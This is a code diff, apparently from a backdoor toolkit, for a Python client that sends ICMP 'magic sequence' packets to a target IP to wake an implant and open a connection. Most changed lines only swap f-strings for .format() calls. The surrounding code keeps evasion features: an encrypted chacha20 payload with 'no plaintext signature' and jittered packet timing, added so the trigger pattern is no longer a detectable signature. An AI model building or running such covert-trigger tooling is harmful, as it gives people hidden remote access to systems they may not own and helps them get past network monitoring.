@@ -100,12 +100,12 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
         sock.settimeout(2)
     except PermissionError:
         print("[!] ERROR: Permission denied")
-        print(f"[!] Run with: sudo {sys.argv[0]} {target_ip}")
+        print("[!] Run with: sudo {} {}".format(sys.argv[0], target_ip))
         return False
 
-    print(f"[*] Target: {target_ip}")
-    print(f"[*] Magic sequence: {MAGIC_SEQ} (chacha20 payload, no plaintext signature)")
-    print(f"[*] Sending {count} packets with interval of {interval}s")
+    print("[*] Target: {}".format(target_ip))
+    print("[*] Magic sequence: {} (chacha20 payload, no plaintext signature)".format(MAGIC_SEQ))
+    print("[*] Sending {} packets with interval of {}s".format(count, interval))
     print()
 
     success_count = 0
@@ -117,24 +117,24 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
             seq = MAGIC_SEQ + (int(time.time()) % SEQ_WINDOW)
             packet = create_icmp_packet(pid, seq)
             sock.sendto(packet, (target_ip, 0))
-            print(f"[+] Packet {i+1}/{count} sent [{len(packet)} bytes]")
+            print("[+] Packet {}/{} sent [{} bytes]".format(i+1, count, len(packet)))
             success_count += 1
             if i < count - 1:
                 # v8.6 (T8): jitter the inter-packet interval so the
                 # fixed 1.0s burst pattern stops being a timing signature.
                 time.sleep(interval * random.uniform(0.8, 1.4))
         except socket.gaierror:
-            print(f"[!] ERROR: Invalid address: {target_ip}")
+            print("[!] ERROR: Invalid address: {}".format(target_ip))
             sock.close()
             return False
         except socket.error as e:
-            print(f"[!] Error sending packet {i+1}: {e}")
+            print("[!] Error sending packet {}: {}".format(i+1, e))
         except Exception as e:
-            print(f"[!] Error sending packet {i+1}: {e}")
+            print("[!] Error sending packet {}: {}".format(i+1, e))
 
     sock.close()
     print()
-    print(f"[GG] {success_count}/{count} packets sent successfully")
+    print("[GG] {}/{} packets sent successfully".format(success_count, count))
     print("[*] Connection should be established within 5-15 seconds")
     print()
     return success_count > 0
@@ -184,7 +184,7 @@ def main():
                     i += 2
                     continue
                 except ValueError:
-                    print(f"[!] Invalid value for count: {sys.argv[i + 1]}")
+                    print("[!] Invalid value for count: {}".format(sys.argv[i + 1]))
                     sys.exit(1)
 
         if sys.argv[i] in ['-i', '--interval']:
@@ -194,10 +194,10 @@ def main():
                     i += 2
                     continue
                 except ValueError:
-                    print(f"[!] Invalid value for interval: {sys.argv[i + 1]}")
+                    print("[!] Invalid value for interval: {}".format(sys.argv[i + 1]))
                     sys.exit(1)
 
-        print(f"[!] Unknown option: {sys.argv[i]}")
+        print("[!] Unknown option: {}".format(sys.argv[i]))
         sys.exit(1)
 
     if count < 1 or count > 10:
